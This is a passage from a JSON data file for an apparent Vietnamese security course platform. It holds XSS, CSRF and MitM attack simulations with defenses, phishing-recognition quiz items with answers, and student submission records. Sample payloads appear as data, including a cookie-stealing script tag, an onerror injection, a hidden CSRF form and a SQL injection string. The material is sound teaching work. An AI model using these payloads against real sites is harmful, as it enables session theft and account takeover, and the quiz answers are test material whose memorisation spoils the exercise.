+          "attackDetail": "Gửi nội dung chứa thẻ <script> hoặc thuộc tính onerror vào ô góp ý/bình luận bài giảng.",
+          "vulnerableOutcome": "Máy chủ lưu nguyên văn chuỗi HTML/JS độc hại vào cơ sở dữ liệu mà không lọc/mã hóa.",
+          "defenseControl": "Làm sạch (Sanitize) dữ liệu đầu vào và luôn coi mọi dữ liệu người dùng là văn bản thuần.",
+          "defendedOutcome": "Dữ liệu được lưu an toàn và gắn cờ hiển thị dưới dạng text thuần không thực thi.",
+          "httpOrSqlLog": "POST /api/comments | content=\"<script>steal(document.cookie)</script>\""
+        },
+        {
+          "stepNumber": 2,
+          "phase": "Phân phối tới nạn nhân",
+          "fromNode": "database",
+          "toNode": "client",
+          "title": "Giảng viên / Sinh viên mở trang chứa bình luận bị nhiễm XSS",
+          "attackDetail": "Trang web đọc bình luận từ CSDL và đổ trực tiếp bằng innerHTML.",
+          "vulnerableOutcome": "Trình duyệt nạn nhân hiểu nhầm thẻ <script> là mã hợp lệ của website và thực thi ngay lập tức!",
+          "defenseControl": "Thực hiện Output Encoding (escapeHtml: biến < thành &lt;) và dùng textContent.",
+          "defendedOutcome": "Trình duyệt hiển thị nguyên văn chuỗi văn bản '<script>...' vô hại, không có mã nào chạy.",
+          "httpOrSqlLog": "[DOM] Vulnerable: innerHTML executed <script> | Defended: rendered as escaped text"
+        },
+        {
+          "stepNumber": 3,
+          "phase": "Đánh cắp phiên / Chặn CSP",
+          "fromNode": "client",
+          "toNode": "attacker",
+          "title": "Mã độc cố gắng đọc document.cookie gửi về máy chủ kẻ tấn công",
+          "attackDetail": "Script độc hại gửi HTTP request ngầm mang theo Session Cookie của giảng viên ra ngoài.",
+          "vulnerableOutcome": "THẤT BẠI: Kẻ tấn công nhận được Session Cookie và chiếm quyền Giảng viên sửa điểm!",
+          "defenseControl": "Kết hợp Cookie cờ HttpOnly + Content-Security-Policy (CSP) chặn script nội tuyến và domain lạ.",
+          "defendedOutcome": "AN TOÀN: document.cookie ẩn hoàn toàn Session Cookie nhờ HttpOnly, đồng thời CSP chặn gửi dữ liệu ra ngoài.",
+          "httpOrSqlLog": "[CSP] Blocked inline script & external connect | HttpOnly Cookie protected"
+        }
+      ],
+      "recommendedDefenses": [
+        "Luôn dùng textContent hoặc Output Encoding (escapeHtml) khi đưa dữ liệu vào HTML.",
+        "Thiết lập Header Content-Security-Policy (CSP) chặt chẽ chặn inline script không hợp lệ.",
+        "Gắn cờ HttpOnly, Secure và SameSite cho toàn bộ Session Cookie.",
+        "Dùng thư viện chuẩn hóa (như DOMPurify) nếu bắt buộc cho phép người dùng soạn thảo Rich HTML."
+      ]
+    },
+    {
+      "id": 5,
+      "type": "CSRF",
+      "title": "Giả mạo yêu cầu đổi email / chuyển khoản (CSRF)",
+      "difficulty": "Trung bình",
+      "chapterId": 4,
+      "isVisitorPreview": false,
+      "status": "active",
+      "summary": "Minh họa cách một trang web độc hại lợi dụng phiên Cookie đang đăng nhập sẵn của nạn nhân để gửi yêu cầu thay đổi thông tin trái phép.",
+      "samplePayloads": [
+        { "label": "Form ẩn tự động gửi POST", "value": "<form action='https://bank.test/transfer' method='POST'>..." },
+        { "label": "Yêu cầu hợp lệ có CSRF Token", "value": "X-CSRF-Token: 9f8a7c6b5d4e3f2a1b0c" }
+      ],
+      "vulnerableCode": "// Cookie không đặt SameSite và API không kiểm tra Anti-CSRF Token:\napp.post('/account/email', (req, res) => updateEmail(req.session.userId, req.body.email));",
+      "secureCode": "// Cookie SameSite=Lax/Strict + Kiểm tra Anti-CSRF Token khớp phiên:\napp.post('/account/email', verifyCsrfToken, (req, res) => updateEmail(req.session.userId, req.body.email));",
+      "steps": [
+        {
+          "stepNumber": 1,
+          "phase": "Duy trì phiên",
+          "fromNode": "client",
+          "toNode": "server",
+          "title": "Sinh viên đang đăng nhập sẵn trên cổng học tập / ngân hàng",
+          "attackDetail": "Trình duyệt lưu Session Cookie hợp lệ để duy trì đăng nhập giữa các trang.",
+          "vulnerableOutcome": "Cookie mặc định tự động đính kèm theo mọi yêu cầu gửi tới tên miền đó.",
+          "defenseControl": "Đặt thuộc tính Cookie SameSite=Lax hoặc Strict khi khởi tạo phiên.",
+          "defendedOutcome": "Trình duyệt không gửi kèm Cookie khi yêu cầu xuất phát từ một tên miền bên ngoài.",
+          "httpOrSqlLog": "Set-Cookie: session=abc123; HttpOnly; Secure; SameSite=Strict"
+        },
+        {
+          "stepNumber": 2,
+          "phase": "Gửi yêu cầu ngầm",
+          "fromNode": "attacker",
+          "toNode": "client",
+          "title": "Nạn nhân mở tab mới vào trang khuyến mãi chứa form ẩn tự động POST",
+          "attackDetail": "Trang độc hại tự động gửi yêu cầu POST đổi email khôi phục sang email của kẻ tấn công.",
+          "vulnerableOutcome": "Trình duyệt vô tình gửi kèm Session Cookie thật → máy chủ tưởng là chính chủ thao tác!",
+          "defenseControl": "Yêu cầu mã Anti-CSRF Token ngẫu nhiên theo phiên mà trang web ngoài không thể đọc được.",
+          "defendedOutcome": "Máy chủ từ chối với lỗi HTTP 403 Forbidden vì thiếu hoặc sai mã Anti-CSRF Token.",
+          "httpOrSqlLog": "[CSRF] Vulnerable: 200 OK Email changed | Defended: 403 Invalid CSRF Token"
+        },
+        {
+          "stepNumber": 3,
+          "phase": "Xác nhận bảo vệ",
+          "fromNode": "server",
+          "toNode": "client",
+          "title": "Bảo vệ thao tác nhạy cảm bằng xác thực lại",
+          "attackDetail": "Các thao tác quan trọng (đổi email, đổi mật khẩu, chuyển tiền) cần thêm lớp xác minh.",
+          "vulnerableOutcome": "Tài khoản bị đổi email khôi phục trong âm thầm.",
+          "defenseControl": "Yêu cầu nhập lại mật khẩu hiện tại hoặc mã 2FA cho thao tác nhạy cảm.",
+          "defendedOutcome": "Yêu cầu giả mạo bị chặn tuyệt đối ở nhiều lớp.",
+          "httpOrSqlLog": "[SECURITY] Re-authentication & CSRF check passed/enforced"
+        }
+      ],
+      "recommendedDefenses": [
+        "Sử dụng Anti-CSRF Token (Synchronizer Token Pattern) cho mọi biểu mẫu POST/PUT/DELETE.",
+        "Đặt thuộc tính Cookie SameSite=Lax hoặc SameSite=Strict.",
+        "Kiểm tra Header Origin / Referer trên máy chủ đối với yêu cầu thay đổi trạng thái.",
+        "Yêu cầu xác thực lại (mật khẩu / 2FA) cho thao tác nhạy cảm."
+      ]
+    },
+    {
+      "id": 6,
+      "type": "MitM",
+      "title": "Nghe lén dữ liệu (Man-in-the-Middle) trên Wi-Fi công cộng",
+      "difficulty": "Nâng cao",
+      "chapterId": 2,
+      "isVisitorPreview": false,
+      "status": "active",
+      "summary": "Minh họa nguy cơ đăng nhập qua kết nối HTTP không mã hóa trên Wi-Fi công cộng và cách HTTPS/TLS mã hóa bảo vệ toàn bộ kênh truyền.",
+      "samplePayloads": [
+        { "label": "Gói tin HTTP không mã hóa", "value": "POST http://portal.test/login -> user=bach&pass=Student@2026!" },
+        { "label": "Gói tin HTTPS/TLS 1.3 mã hóa", "value": "TLSv1.3 Encrypted Application Data [0x9a4f8c1e...]" }
+      ],
+      "vulnerableCode": "http://portal.example.edu/login (Truyền bản rõ Plaintext, không HSTS)",
+      "secureCode": "https://portal.example.edu/login (TLS 1.3 + HSTS max-age=31536000; includeSubDomains)",
+      "steps": [
+        {
+          "stepNumber": 1,
+          "phase": "Chặn giữa kênh truyền",
+          "fromNode": "attacker",
+          "toNode": "client",
+          "title": "Kẻ tấn công dựng điểm phát Wi-Fi giả mạo (Evil Twin)",
+          "attackDetail": "Sinh viên kết nối vào Wi-Fi 'Free_Coffee_WiFi' do kẻ tấn công kiểm soát lưu lượng đi qua.",
+          "vulnerableOutcome": "Mọi gói tin đi từ máy sinh viên ra Internet đều đi qua máy của kẻ tấn công.",
+          "defenseControl": "Ưu tiên dùng 4G/5G hoặc bật VPN đáng tin cậy khi dùng Wi-Fi công cộng.",
+          "defendedOutcome": "Lưu lượng được bọc thêm đường hầm mã hóa VPN ngay từ thiết bị.",
+          "httpOrSqlLog": "[NET] Gateway ARP/AP routed through 192.168.100.1 (Attacker AP)"
+        },
+        {
+          "stepNumber": 2,
+          "phase": "Gửi thông tin đăng nhập",
+          "fromNode": "client",
+          "toNode": "server",
+          "title": "Trình duyệt gửi biểu mẫu đăng nhập qua mạng",
+          "attackDetail": "Nếu trang web chỉ chạy HTTP thường, tên đăng nhập và mật khẩu đi qua mạng dưới dạng chữ đọc được.",
+          "vulnerableOutcome": "Kẻ tấn công dùng công cụ bắt gói tin (Packet Sniffer) đọc trọn mật khẩu bản rõ!",
+          "defenseControl": "Bắt buộc HTTPS (TLS 1.3) + Header HSTS ngăn hạ cấp xuống HTTP.",
+          "defendedOutcome": "Kẻ tấn công chỉ thấy chuỗi byte mã hóa ngẫu nhiên, không thể đọc hay sửa gói tin.",
+          "httpOrSqlLog": "[SNIFF] HTTP: pass=Student@2026! | HTTPS/TLS1.3: <Encrypted Ciphertext>"
+        },
+        {
+          "stepNumber": 3,
+          "phase": "Kiểm chứng chứng chỉ số",
+          "fromNode": "server",
+          "toNode": "client",
+          "title": "Trình duyệt kiểm tra chứng chỉ SSL/TLS của máy chủ",
+          "attackDetail": "Kẻ tấn công cố chèn chứng chỉ tự ký giả mạo để giải mã HTTPS.",
+          "vulnerableOutcome": "Nếu người dùng phớt lờ cảnh báo đỏ và bấm 'Tiếp tục không an toàn', dữ liệu vẫn bị lộ.",
+          "defenseControl": "Không bao giờ bỏ qua cảnh báo chứng chỉ SSL; kích hoạt HSTS Preload.",
+          "defendedOutcome": "Trình duyệt chặn cứng kết nối giả mạo, bảo vệ tuyệt đối bí mật & toàn vẹn dữ liệu.",
+          "httpOrSqlLog": "[TLS] Certificate Authority validation failed → Connection terminated safely"
+        }
+      ],
+      "recommendedDefenses": [
+        "Bắt buộc sử dụng HTTPS (TLS 1.2/1.3) trên toàn bộ trang web và API.",
+        "Cấu hình Header Strict-Transport-Security (HSTS) chống tấn công hạ cấp SSL Stripping.",
+        "Không bỏ qua cảnh báo chứng chỉ bảo mật trên trình duyệt và dùng VPN khi ở mạng công cộng."
+      ]
+    }
+  ],
+  "awarenessQuestions": [
+    {
+      "id": 1,
+      "chapterId": 5,
+      "category": "Email Phishing",
+      "difficulty": "Cơ bản",
+      "points": 10,
+      "status": "active",
+      "senderName": "Trung tâm Khuyến mãi Toàn cầu",
+      "senderEmail": "winner-prize@lucky-gift-2026.xyz",
+      "subject": "CHÚC MỪNG! Bạn trúng thưởng iPhone 17 Pro – Nhận ngay trong 15 phút!",
+      "displayLinkText": "https://apple-vietnam-gifts.com/claim",
+      "actualUrl": "http://steal-account-2026.xyz/login.php?ref=gift",
+      "attachment": "",
+      "scenario": "Email thông báo 'trúng thưởng' giá trị lớn không rõ nguồn gốc, hối thúc bấm liên kết và yêu cầu nhập email trường kèm mật khẩu để 'xác minh nhận quà'.",
+      "redFlags": ["Tên miền gửi lạ (.xyz)", "URL đích không khớp chữ hiển thị", "Tạo tâm lý khẩn cấp / mồi nhử trúng thưởng", "Yêu cầu cung cấp mật khẩu"],
+      "answer": "Nguy hiểm",
+      "explanation": "Đây là dấu hiệu lừa đảo (Phishing) kinh điển: không một tổ chức uy tín nào yêu cầu mật khẩu qua email để nhận thưởng, đồng thời liên kết thực tế trỏ về tên miền độc hại."
+    },
+    {
+      "id": 2,
+      "chapterId": 5,
+      "category": "Email Giả mạo Ngân hàng",
+      "difficulty": "Cơ bản",
+      "points": 10,
+      "status": "active",
+      "senderName": "Bộ phận Bảo mật Vietcombank",
+      "senderEmail": "alert@vietcombank-security.tk",
+      "subject": "[KHẨN CẤP] Tài khoản ngân hàng của bạn sẽ bị khóa sau 30 phút!",
+      "displayLinkText": "https://vietcombank.com.vn/xac-minh-tai-khoan",
+      "actualUrl": "http://vcb-login-verify.tk/auth/otp-input",
+      "attachment": "Bien_ban_xac_minh.pdf.exe",
+      "scenario": "Email đe dọa khóa tài khoản sau 30 phút, yêu cầu mở tệp đính kèm hoặc bấm link nhập tên đăng nhập, mật khẩu và mã OTP để mở khóa.",
+      "redFlags": ["Tên miền giả mạo (.tk)", "Tệp đính kèm đuôi kép (.pdf.exe)", "Đe dọa khóa tài khoản khẩn cấp", "Yêu cầu mã OTP"],
+      "answer": "Nguy hiểm",
+      "explanation": "Tên miền chính thức là vietcombank.com.vn chứ không phải .tk. Ngoài ra tệp đính kèm '.pdf.exe' là chương trình thực thi chứa nguy cơ mã độc rất cao."
+    },
+    {
+      "id": 3,
+      "chapterId": 5,
+      "category": "Thông báo Nội bộ Chính thống",
+      "difficulty": "Cơ bản",
+      "points": 10,
+      "status": "active",
+      "senderName": "Phòng Đào tạo Đại học – TLU",
+      "senderEmail": "daotao@tlu.edu.vn",
+      "subject": "Thông báo lịch thi kết thúc học phần CSE122 học kỳ 1",
+      "displayLinkText": "https://sinhvien.tlu.edu.vn/lich-thi",
+      "actualUrl": "https://sinhvien.tlu.edu.vn/lich-thi",
+      "attachment": "Lich_thi_HK1_CSE122.pdf",
+      "scenario": "Email gửi từ địa chỉ tên miền chính thức @tlu.edu.vn, thông báo lịch thi học kỳ, không yêu cầu mật khẩu hay OTP, đường dẫn HTTPS khớp hoàn toàn tên miền nhà trường.",
+      "redFlags": [],
+      "answer": "An toàn",
+      "explanation": "Người gửi sử dụng đúng tên miền chính thức của trường (@tlu.edu.vn), đường dẫn HTTPS khớp 100% URL hiển thị, tệp đính kèm đúng định dạng .pdf và không yêu cầu thông tin nhạy cảm."
+    },
+    {
+      "id": 4,
+      "chapterId": 5,
+      "category": "Giả mạo IT Helpdesk",
+      "difficulty": "Trung bình",
+      "points": 10,
+      "status": "active",
+      "senderName": "IT Support Microsoft 365",
+      "senderEmail": "admin-reset@m1crosoft-support-edu.com",
+      "subject": "Hộp thư sinh viên đã đầy 99% – Gia hạn dung lượng ngay",
+      "displayLinkText": "https://outlook.office.com/quota",
+      "actualUrl": "https://m1crosoft-support-edu.com/owa-login",
+      "attachment": "",
+      "scenario": "Email sử dụng kỹ thuật thay chữ 'i' thành số '1' (m1crosoft-support-edu.com), thông báo hộp thư sắp ngưng hoạt động nếu không đăng nhập xác nhận ngay.",
+      "redFlags": ["Typosquatting (m1crosoft thay vì microsoft)", "URL đích không khớp outlook.office.com", "Tạo áp lực mất quyền truy cập email"],
+      "answer": "Nguy hiểm",
+      "explanation": "Kẻ tấn công dùng tên miền đánh lừa thị giác 'm1crosoft' (số 1). Khi nghi ngờ thông báo IT, hãy tự gõ địa chỉ trang chủ chính thức hoặc liên hệ trực tiếp bộ phận CNTT."
+    },
+    {
+      "id": 5,
+      "chapterId": 5,
+      "category": "Liên kết Rút gọn Không rõ nguồn",
+      "difficulty": "Trung bình",
+      "points": 10,
+      "status": "active",
+      "senderName": "Bạn cùng lớp (Tài khoản mới)",
+      "senderEmail": "nguyenvana.temp99@gmail.com",
+      "subject": "Xem giúp mình tài liệu đề cương ôn thi môn ATTT nhé",
+      "displayLinkText": "https://bit.ly/de-cuong-attt-2026",
+      "actualUrl": "https://bit.ly/de-cuong-attt-2026 (Chuyển hướng ẩn chưa xác minh đích)",
+      "attachment": "",
+      "scenario": "Nhận tin nhắn từ một địa chỉ Gmail cá nhân lạ tự xưng là bạn cùng lớp, chỉ gửi duy nhất một đường link rút gọn bit.ly không có ngữ cảnh rõ ràng.",
+      "redFlags": ["Email lạ không phải email trường", "Đường link rút gọn che giấu tên miền đích", "Thiếu ngữ cảnh xác thực người gửi"],
+      "answer": "Nghi ngờ",
+      "explanation": "Link rút gọn chưa chắc đã là mã độc nhưng che giấu hoàn toàn URL đích và đến từ tài khoản lạ. Cần xếp vào mức 'Nghi ngờ' và kiểm tra lại với người gửi qua kênh khác hoặc dùng công cụ giải mã link trước khi mở."
+    },
+    {
+      "id": 6,
+      "chapterId": 5,
+      "category": "Quishing (Mã QR giả mạo)",
+      "difficulty": "Trung bình",
+      "points": 10,
+      "status": "active",
+      "senderName": "Thông báo dán tại sảnh (Quét QR)",
+      "senderEmail": "qr-poster@unknown-source",
+      "subject": "Quét mã QR nhận hỗ trợ tiền điện sinh viên 2.000.000đ",
+      "displayLinkText": "QR Code dán đè lên bảng thông báo",
+      "actualUrl": "http://ho-tro-sv-nhan-tien.top/nap-the-xac-minh",
+      "attachment": "",
+      "scenario": "Một mã QR lạ được dán đè lên áp-phích thông báo, khi quét mở ra trang HTTP lạ yêu cầu nhập số thẻ ngân hàng và mã CVV để 'nhận tiền hỗ trợ'.",
+      "redFlags": ["Giao thức HTTP không bảo mật", "Tên miền lạ (.top)", "Yêu cầu số thẻ ngân hàng & mã CVV", "Dán đè vật lý bất thường"],
+      "answer": "Nguy hiểm",
+      "explanation": "Đây là hình thức tấn công Quishing (QR Phishing). Không bao giờ nhập thông tin thẻ ngân hàng/CVV để 'nhận tiền hỗ trợ' qua một trang web lạ."
+    },
+    {
+      "id": 7,
+      "chapterId": 5,
+      "category": "Cảnh báo Bảo mật GitHub Hợp lệ",
+      "difficulty": "Trung bình",
+      "points": 10,
+      "status": "active",
+      "senderName": "GitHub Security",
+      "senderEmail": "noreply@github.com",
+      "subject": "[GitHub] A new SSH key was added to your account",
+      "displayLinkText": "https://github.com/settings/keys",
+      "actualUrl": "https://github.com/settings/keys",
+      "attachment": "",
+      "scenario": "Thông báo tự động từ noreply@github.com ngay sau khi chính bạn vừa thêm khóa SSH mới vào tài khoản GitHub; liên kết trỏ đúng https://github.com/settings/keys.",
+      "redFlags": [],
+      "answer": "An toàn",
+      "explanation": "Email trùng khớp hành động bạn vừa thực hiện, gửi từ đúng tên miền github.com, liên kết HTTPS chính chủ và không yêu cầu nhập mật khẩu trong email."
+    },
+    {
+      "id": 8,
+      "chapterId": 5,
+      "category": "Kỹ thuật Xã hội (Giả danh Giảng viên)",
+      "difficulty": "Nâng cao",
+      "points": 10,
+      "status": "active",
+      "senderName": "TS. Nguyễn Quang Minh (Email cá nhân lạ)",
+      "senderEmail": "minh.nguyen.gv.urgent@gmail.com",
+      "subject": "Thầy đang họp gấp, em mua hộ thầy 3 thẻ quà tặng nhé",
+      "displayLinkText": "",
+      "actualUrl": "",
+      "attachment": "",
+      "scenario": "Email dùng tên hiển thị của giảng viên nhưng gửi từ Gmail lạ, nói đang bận họp không nghe máy được và nhờ sinh viên mua gấp mã thẻ cào/quà tặng gửi qua email.",
+      "redFlags": ["Không dùng email công vụ @tlu.edu.vn", "Yêu cầu tài chính / mua thẻ gấp", "Ngăn nạn nhân gọi điện xác minh ('đang họp')"],
+      "answer": "Nguy hiểm",
+      "explanation": "Đây là kịch bản mạo danh lãnh đạo/giảng viên (CEO/Authority Fraud). Luôn xác minh trực tiếp qua số điện thoại quen biết hoặc kênh lớp học chính thức."
+    },
+    {
+      "id": 9,
+      "chapterId": 5,
+      "category": "Yêu cầu Quyền Ứng dụng Bên thứ 3",
+      "difficulty": "Nâng cao",
+      "points": 10,
+      "status": "active",
+      "senderName": "Ứng dụng Đọc PDF Miễn phí",
+      "senderEmail": "notify@free-pdf-tools-online.net",
+      "subject": "Đăng nhập bằng tài khoản Google để xem tài liệu lớp",
+      "displayLinkText": "https://accounts.google.com/o/oauth2/auth",
+      "actualUrl": "https://accounts.google.com/o/oauth2/auth?scope=mail.read+drive.full",
+      "attachment": "",
+      "scenario": "Một công cụ đọc PDF miễn phí xin quyền OAuth 'Đọc toàn bộ Email và chỉnh sửa toàn bộ Google Drive' chỉ để mở 1 tệp PDF.",
+      "redFlags": ["Yêu cầu quyền vượt quá chức năng (Over-privileged OAuth)", "Nguy cơ lộ toàn bộ hộp thư & Drive"],
+      "answer": "Nghi ngờ",
+      "explanation": "Dù đường dẫn OAuth của Google là thật, ứng dụng bên thứ 3 đang đòi quyền quá mức cần thiết (vi phạm nguyên tắc Đặc quyền tối thiểu). Cần từ chối cấp quyền và kiểm tra kỹ nhà phát triển."
+    },
+    {
+      "id": 10,
+      "chapterId": 5,
+      "category": "Chia sẻ Tài liệu Google Drive Chính thống",
+      "difficulty": "Cơ bản",
+      "points": 10,
+      "status": "active",
+      "senderName": "ThS. Lê Thu Hương (qua Google Drive)",
+      "senderEmail": "drive-shares-dm-noreply@google.com",
+      "subject": "Slide Bài giảng Chương 4 – OWASP Top 10 đã được chia sẻ với bạn",
+      "displayLinkText": "https://drive.google.com/file/d/cse122-owasp-slide/view",
+      "actualUrl": "https://drive.google.com/file/d/cse122-owasp-slide/view",
+      "attachment": "",
+      "scenario": "Thông báo chia sẻ bài giảng từ giảng viên bộ môn đúng lịch học, liên kết HTTPS trỏ trực tiếp tới drive.google.com và chỉ cấp quyền xem tài liệu.",
+      "redFlags": [],
+      "answer": "An toàn",
+      "explanation": "Nguồn gửi hợp lệ từ hệ thống Google Drive, đúng ngữ cảnh học phần đang học và URL chính xác tuyệt đối."
+    }
+  ],
+  "cryptoLabs": [
+    {
+      "id": 1,
+      "chapterId": 2,
+      "title": "Lab 1: Mã hóa đối xứng Caesar & AES-256",
+      "type": "symmetric",
+      "difficulty": "Cơ bản",
+      "description": "Thử mã hóa và giải mã văn bản bằng khóa bí mật chung, quan sát bản mã khi thay đổi khóa dịch chuyển.",
+      "status": "active"
+    },
+    {
+      "id": 2,
+      "chapterId": 2,
+      "title": "Lab 2: Cặp khóa Bất đối xứng RSA & Chữ ký số",
+      "type": "asymmetric",
+      "difficulty": "Trung bình",
+      "description": "Sinh cặp khóa Public/Private, ký số một thông điệp và kiểm chứng việc sửa 1 ký tự làm hỏng chữ ký.",
+      "status": "active"
+    },
+    {
+      "id": 3,
+      "chapterId": 3,
+      "title": "Lab 3: Hàm băm SHA-256 & Hiệu ứng Tuyết lở (Avalanche)",
+      "type": "hash",
+      "difficulty": "Cơ bản",
+      "description": "Băm hai chuỗi chỉ khác nhau 1 ký tự bằng Web Crypto SHA-256 để đo phần trăm bit thay đổi và thử ghép Salt.",
+      "status": "active"
+    },
+    {
+      "id": 4,
+      "chapterId": 3,
+      "title": "Lab 4: Cây Mật khẩu, Entropy & AI-1 Guidance",
+      "type": "password",
+      "difficulty": "Cơ bản",
+      "description": "Kiểm định mật khẩu theo chính sách mật khẩu đang kích hoạt, tính số bit Entropy và thời gian bẻ khóa ước tính.",
+      "status": "active"
+    },
+    {
+      "id": 5,
+      "chapterId": 3,
+      "title": "Lab 5: Thiết kế Ma trận Xác thực Đa yếu tố (MFA Matrix)",
+      "type": "mfa",
+      "difficulty": "Trung bình",
+      "description": "Lựa chọn tổ hợp yếu tố xác thực (Biết / Có / Sinh trắc) và đánh giá sức chống chịu trước 5 kiểu tấn công.",
+      "status": "active"
+    },
+    {
+      "id": 6,
+      "chapterId": 6,
+      "title": "Lab 6: Kiểm tra Cấu hình TLS & Chính sách Lưu trữ Mật khẩu",
+      "type": "policy",
+      "difficulty": "Nâng cao",
+      "description": "Đánh giá quy trình lưu mật khẩu có Salt và xác thực phiên an toàn cho ứng dụng web sinh viên.",
+      "status": "active"
+    }
+  ],
+  "submissions": [
+    {
+      "id": 1,
+      "userId": 4,
+      "studentName": "TRẦN XUÂN BÁCH",
+      "studentCode": "2551271124",
+      "type": "awareness",
+      "title": "Bài tập Nhận thức Bảo mật – Đợt 1 (Email & URL Phishing)",
+      "chapterId": 5,
+      "answersSummary": "Đúng 9/10 tình huống · Phát hiện tốt tên miền .tk, typosquatting m1crosoft và tệp .pdf.exe.",
+      "studentNote": "Em đã kiểm tra URL đích thật và đánh dấu đầy đủ red flags trước khi nộp.",
+      "score": 90,
+      "status": "passed",
+      "teacherFeedback": "Bài làm rất tốt, phân tích rõ dấu hiệu tên miền giả mạo và OAuth vượt quyền.",
+      "gradedBy": "TS. Nguyễn Quang Minh",
+      "submittedAt": "2026-12-08T14:20:00Z",
+      "gradedAt": "2026-12-09T09:15:00Z"
+    },
+    {
+      "id": 2,
+      "userId": 4,
+      "studentName": "TRẦN XUÂN BÁCH",
+      "studentCode": "2551271124",
+      "type": "attack-sim",
+      "title": "Báo cáo Thực hành Mô phỏng: SQL Injection & Phòng thủ",
+      "chapterId": 4,
+      "answersSummary": "Đã hoàn thành 4/4 bước ở cả chế độ Lỗ hổng và Phòng thủ với payload ' OR '1'='1' --.",
+      "studentNote": "Đề xuất sử dụng Prepared Statement kết hợp kiểm tra định dạng email và phân quyền DB tối thiểu.",
+      "score": null,
+      "status": "pending",
+      "teacherFeedback": "",
+      "gradedBy": "",
+      "submittedAt": "2026-12-11T16:40:00Z",
+      "gradedAt": null
+    },
+    {
+      "id": 3,
+      "userId": 5,
+      "studentName": "Nguyễn Minh Khôi",
+      "studentCode": "2551271125",
+      "type": "crypto-lab",
+      "title": "Thực hành Crypto & Auth Lab: SHA-256 Avalanche & Ma trận MFA",
+      "chapterId": 3,
+      "answersSummary": "Đo hiệu ứng tuyết lở đạt 51.2% bit đổi · Đề xuất tổ hợp Password + FIDO2 Passkey đạt 98/100 điểm an toàn.",
+      "studentNote": "Em so sánh SMS OTP và FIDO2 và nhận thấy FIDO2 chống Phishing vượt trội.",
+      "score": 95,
+      "status": "passed",
+      "teacherFeedback": "Xuất sắc! Hiểu đúng bản chất gắn kết tên miền của FIDO2 và hiệu ứng tuyết lở của SHA-256.",
+      "gradedBy": "TS. Nguyễn Quang Minh",
+      "submittedAt": "2026-12-09T10:05:00Z",
+      "gradedAt": "2026-12-10T08:00:00Z"
+    },
+    {
+      "id": 4,
+      "userId": 5,
+      "studentName": "Nguyễn Minh Khôi",
+      "studentCode": "2551271125",
+      "type": "awareness",
+      "title": "Bài tập Nhận thức Bảo mật – Đợt 1 (Email & URL Phishing)",
+      "chapterId": 5,
+      "answersSummary": "Đúng 8/10 tình huống · Còn phân vân ở câu OAuth vượt quyền và link rút gọn.",
+      "studentNote": "Em nộp bài nhận thức đợt 1, mong thầy góp ý thêm câu 9.",
+      "score": null,
+      "status": "pending",
+      "teacherFeedback": "",
+      "gradedBy": "",
+      "submittedAt": "2026-12-11T19:12:00Z",
+      "gradedAt": null
+    },
+    {
+      "id": 5,
+      "userId": 6,
+      "studentName": "Lê Hoàng Nam",
+      "studentCode": "2551271126",
+      "type": "awareness",
+      "title": "Bài tập Nhận thức Bảo mật – Đợt 1 (Email & URL Phishing)",
+      "chapterId": 5,
+      "answersSummary": "Đúng 10/10 tình huống · Phân loại chính xác toàn bộ email an toàn, nghi ngờ và nguy hiểm.",
+      "studentNote": "Hoàn thành đủ 10 tình huống kèm giải thích ngắn.",
+      "score": 100,
+      "status": "passed",
+      "teacherFeedback": "Tuyệt đối 100/100, tư duy phản xạ bảo mật rất vững.",
+      "gradedBy": "ThS. Lê Thu Hương",
+      "submittedAt": "2026-12-08T11:00:00Z",
+      "gradedAt": "2026-12-08T17:30:00Z"
+    },
+    {
+      "id": 6,
+      "userId": 7,
+      "studentName": "Phạm Thảo Vy",
+      "studentCode": "2551271127",
+      "type": "awareness",
+      "title": "Bài tập Nhận thức Bảo mật – Đợt 1 (Email & URL Phishing)",
+      "chapterId": 5,
+      "answersSummary": "Đúng 4/10 tình huống · Nhầm lẫn một số email giả mạo IT Helpdesk và tệp .pdf.exe là An toàn.",
+      "studentNote": "Em làm hơi nhanh nên chưa kiểm tra kỹ địa chỉ URL đích.",
+      "score": 45,
+      "status": "failed",
+      "teacherFeedback": "Chưa đạt. Em cần ôn lại Bài 5.1, chú ý soi kỹ tên miền sau dấu @ và đuôi tệp đính kèm rồi nộp lại nhé.",
+      "gradedBy": "TS. Nguyễn Quang Minh",
+      "submittedAt": "2026-12-09T15:30:00Z",
+      "gradedAt": "2026-12-10T10:20:00Z"
+    },
+    {
+      "id": 7,
+      "userId": 7,
+      "studentName": "Phạm Thảo Vy",
+      "studentCode": "2551271127",
+      "type": "crypto-lab",
+      "title": "Thực hành Crypto & Auth Lab: Cây Mật khẩu & Chính sách NIST",
+      "chapterId": 3,
+      "answersSummary": "Đã thử nghiệm 3 mật khẩu và áp dụng gợi ý Passphrase từ AI-1 đạt 88 bits Entropy.",
+      "studentNote": "Em đã hiểu lý do cần mật khẩu dài tối thiểu 12 ký tự.",
+      "score": null,
+      "status": "pending",
+      "teacherFeedback": "",
+      "gradedBy": "",
+      "submittedAt": "2026-12-12T08:45:00Z",
+      "gradedAt": null
+    },
+    {
+      "id": 8,
+      "userId": 6,
+      "studentName": "Lê Hoàng Nam",
+      "studentCode": "2551271126",
+      "type": "attack-sim",
+      "title": "Báo cáo Thực hành Mô phỏng: Stored XSS & CSP",
+      "chapterId": 4,
+      "answersSummary": "Hoàn thành mô phỏng XSS với payload <img src=x onerror=...>, phân tích vai trò escapeHtml và HttpOnly.",
+      "studentNote": "Cần kết hợp cả Output Encoding và CSP để phòng thủ chiều sâu.",
+      "score": 92,
+      "status": "passed",
+      "teacherFeedback": "Phân tích sắc bén, trình bày rõ cơ chế HttpOnly ngăn đánh cắp cookie.",
+      "gradedBy": "ThS. Lê Thu Hương",
+      "submittedAt": "2026-12-10T13:20:00Z",
+      "gradedAt": "2026-12-11T09:00:00Z"
+    }
+  ],
+  "passwordPolicies": [
+    {
+      "id": 1,
+      "name": "Chính sách Chuẩn Sinh viên SecureLearn (Đang áp dụng)",
+      "minLength": 12,
+      "requireUpper": true,
+      "requireLower": true,
+      "requireNumber": true,
+      "requireSpecial": true,
+      "blockCommonWords": true,
+      "maxAgeDays": 180,
+      "isActive": true,
+      "status": "active",
+      "description": "Tiêu chuẩn khuyến nghị hiện hành cho toàn bộ tài khoản sinh viên & học liệu thực hành."
+    },
+    {
+      "id": 2,
+      "name": "Chính sách Quản trị viên & Giảng viên (NIST SP 800-63B Cao)",
+      "minLength": 14,
+      "requireUpper": true,
+      "requireLower": true,
+      "requireNumber": true,
+      "requireSpecial": true,
+      "blockCommonWords": true,
+      "maxAgeDays": 90,
+      "isActive": false,
+      "status": "active",
